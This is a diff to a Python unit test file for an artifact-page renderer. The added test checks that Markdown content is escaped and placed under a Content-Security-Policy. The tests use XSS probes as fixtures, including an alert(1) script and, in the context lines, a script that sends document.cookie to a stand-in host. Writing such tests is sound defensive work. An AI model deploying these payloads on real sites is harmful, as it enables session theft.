@@ -45,6 +45,22 @@ class ArtifactsTest(unittest.TestCase):
             (d / name.replace("_", ".", 1) if name in ("index_html", "data_json") else d / name).write_text(text)
         return d
 
+    def test_a_markdown_page_shows_its_text_and_runs_nothing_of_it(self):
+        d = self.put("books", **{"index.md": "Intro\n\n# Three *books*\n\n| B | P |\n|---|--:|\n"
+                                            "| [One](https://example.test/1) | 10 |\n\n<script>alert(1)</script>"})
+        page = artifacts.page("wisp", "books")
+        [listed] = artifacts.listing("wisp")
+        self.assertEqual((page["title"], page["source"], page["kind"], page["version"]),
+                         ("Three books", "index.md", "page", listed["version"]))
+        self.assertTrue(page["html"].startswith('<!doctype html><meta http-equiv="Content-Security-Policy"'))
+        self.assertEqual(page["html"].count("<script"), 1)                  # the supervisor's own, for comments
+        self.assertIn("&lt;script&gt;alert(1)", page["html"])
+        self.assertIn('href="https://example.test/1"', page["html"])
+        (d / "index.html").write_text("<title>Live</title>")                # grown into a page of its own
+        page = artifacts.page("wisp", "books")
+        self.assertEqual((page["title"], page["source"]), ("Live", "index.html"))
+        self.assertNotEqual(page["version"], listed["version"])
+
     def test_the_policy_comes_before_anything_the_page_says_and_forbids_every_load(self):
         # A script placed before <head> must still be governed: the policy is the document's first element
         self.put("board", index_html="<!DOCTYPE html><script>fetch('https://x.example/'+document.cookie)</script>"
